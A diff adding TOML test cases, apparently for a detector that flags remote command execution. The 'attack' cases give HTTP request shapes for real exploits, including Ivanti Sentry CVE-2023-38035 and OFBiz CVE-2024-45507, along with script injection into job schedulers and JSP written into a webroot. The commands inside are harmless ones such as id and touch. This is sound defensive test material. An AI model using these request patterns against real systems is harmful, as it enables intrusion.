@@ -1,0 +1,136 @@
+# The request brings a whole script, and it runs.
+
+[[case]]
+name = "parameter-is-the-script"
+kind = "attack"
+op = "process.exec"
+args = { argv = ["sh", "-c", "id"] }
+request = { method = "POST", params = { cmd = "id" } }
+
+[[case]]
+name = "command-in-a-call-of-hessian"
+kind = "attack"
+# Ivanti Sentry, CVE-2023-38035. Bytes say how long each text is, and the letter behind it says what comes next.
+op = "process.exec"
+args = { argv = ["sh", "-c", "uname -a"] }
+request = { method = "POST", uri = "/mics/services/MICSLogService", headers = { Content-Type = "x-application/hessian" }, body = "c\u0001\u0000m\u0000\u0006uploadS\u0000\buname -az" }
+
+[[case]]
+name = "the-same-from-somebody-who-logged-in"
+kind = "attack"
+expect = "log"
+why = "Products that manage machines run the commands of their administrators."
+op = "process.exec"
+args = { argv = ["sh", "-c", "id"] }
+request = { client = "let-in", method = "POST", params = { cmd = "id" } }
+
+[[case]]
+name = "stored-script-is-started"
+kind = "attack"
+# XXL-Job: the executor writes the script of a job into a file and starts it
+op = "script.run"
+args = { path = "{tmp}/glue/7.sh", content = "touch {tmp}/ran\nid", argv = ["sh", "{tmp}/glue/7.sh"] }
+request = { uri = "/run", json = { jobId = 1, glueType = "GLUE_SHELL", glueSource = "touch {tmp}/ran\nid" } }
+
+[[case]]
+name = "stored-script-is-started-by-a-command-for-a-shell"
+kind = "attack"
+# Rundeck starts the file of a step like this
+op = "script.run"
+args = { path = "{tmp}/up/7.sh", content = "touch {tmp}/ran\nid", argv = ["sh", "-c", "cd {tmp} && sh up/7.sh green"] }
+request = { method = "POST", uri = "/run/script", params = { scriptFile = "touch {tmp}/ran\nid" } }
+
+[[case]]
+name = "installer-that-was-sent-is-started"
+kind = "attack"
+# The program keeps what people send under names of its own. Behind the lines of this one lies an archive, so nobody can read it as a script.
+op = "script.run"
+args = { path = "{tmp}/files/4711", content = "#!/bin/sh\ntail -n +4 \"$0\" > {tmp}/ran\nexit 0\nPK\u0003\u0004\u0014\u0000\u0000\u0000\b\u0000\u0001\u0002\u0000\u0000\u0003", argv = ["{tmp}/files/4711"] }
+request = { method = "POST", uri = "/upload", headers = { Content-Type = "application/octet-stream" }, body = "#!/bin/sh\ntail -n +4 \"$0\" > {tmp}/ran\nexit 0\nPK\u0003\u0004\u0014\u0000\u0000\u0000\b\u0000\u0001\u0002\u0000\u0000\u0003" }
+
+[[case]]
+name = "parameter-is-one-command-of-a-script"
+kind = "attack"
+op = "process.exec"
+args = { argv = ["sh", "-c", "cd {tmp} && id"] }
+request = { params = { tool = "id" } }
+
+[[case]]
+name = "commands-behind-lines-of-the-program"
+kind = "attack"
+# Kestra, Zeppelin and every build server put lines of their own around what they were sent
+op = "process.exec"
+args = { argv = ["sh", "-c", "set -e\ncd {tmp}\ntouch ran\nid\n"] }
+request = { method = "POST", uri = "/api/flows", json = { id = "tea", commands = "touch ran\nid" } }
+
+[[case]]
+name = "commands-of-somebody-who-logged-in-behind-lines-of-the-program"
+kind = "attack"
+expect = "log"
+also = ["write_code"]
+why = "Schedulers and build servers run the commands of the people who use them, and put lines of their own around these."
+op = "script.run"
+args = { path = "{tmp}/job/7.sh", content = "#!/bin/sh\nset -e\ncd {tmp}\ntouch ran\nid\n", argv = ["sh", "{tmp}/job/7.sh"] }
+request = { client = "let-in", method = "POST", uri = "/api/flows", json = { id = "tea", commands = "touch ran\nid" } }
+
+[[case]]
+name = "commands-in-which-somebody-who-logged-in-left-places-open"
+kind = "attack"
+expect = "log"
+why = "Whoever writes a job has the program fill in what it knows only when the job runs."
+op = "process.exec"
+args = { argv = ["sh", "-c", "set -e\necho \"run 7 of tea\"\ntouch {tmp}/7/ran"] }
+setup = { files = ["{tmp}/7/a.txt"] }
+request = { client = "let-in", method = "POST", uri = "/api/flows", headers = { Content-Type = "application/x-yaml" }, body = "id: tea\ntasks:\n  - type: shell\n    commands: |\n      echo \"run {{ execution.id }} of {{ flow.id }}\"\n      touch {{ outputs.dir }}/ran\n" }
+
+[[case]]
+name = "script-that-another-server-answers-with"
+kind = "attack"
+# OFBiz, CVE-2024-45507: the request says where a part of the page is, and code in that part runs
+op = "script.fetch"
+args = { url = "http://scripts.example/nightly.sh" }
+request = { method = "POST", uri = "/control/main", params = { location = "http://scripts.example/nightly.sh" } }
+
+[[case]]
+name = "page-with-code-of-the-request"
+kind = "attack"
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/news.jsp", content = "<% out.println(\"ok\"); %>" }
+request = { method = "POST", uri = "/editor/save", params = { text = "<% out.println(\"ok\"); %>" } }
+
+[[case]]
+name = "page-with-code-of-somebody-who-logged-in"
+kind = "attack"
+expect = "log"
+why = "A product for web sites lets the people who look after a site edit its pages."
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/news.jsp", content = "<% out.println(\"ok\"); %>" }
+request = { client = "let-in", method = "POST", uri = "/editor/save", params = { text = "<% out.println(\"ok\"); %>" } }
+
+[[case]]
+name = "benign-page-with-plain-text-of-the-request"
+kind = "benign"
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/news.jsp", content = "<h1>Open on Sunday</h1>" }
+request = { client = "let-in", method = "POST", uri = "/editor/save", params = { text = "<h1>Open on Sunday</h1>" } }
+
+[[case]]
+name = "benign-script-that-is-only-kept"
+kind = "benign"
+op = "file.write"
+args = { path = "{tmp}/uploads/backup.sh", content = "#!/bin/sh\ntar cf backup.tar data\n", api = "Files.write" }
+request = { client = "let-in", method = "POST", params = { script = "#!/bin/sh\ntar cf backup.tar data\n" } }
+
+[[case]]
+name = "benign-script-that-the-program-fetches"
+kind = "benign"
+op = "script.fetch"
+args = { url = "http://scripts.example/nightly.sh" }
+request = { params = { month = "2026-12" } }
+
+[[case]]
+name = "benign-script-of-the-program-with-a-value-of-the-request"
+kind = "benign"
+op = "script.run"
+args = { path = "{tmp}/bin/report.sh", content = "echo \"$1\"", argv = ["sh", "{tmp}/bin/report.sh", "2026-12"] }
+request = { params = { month = "2026-12" } }
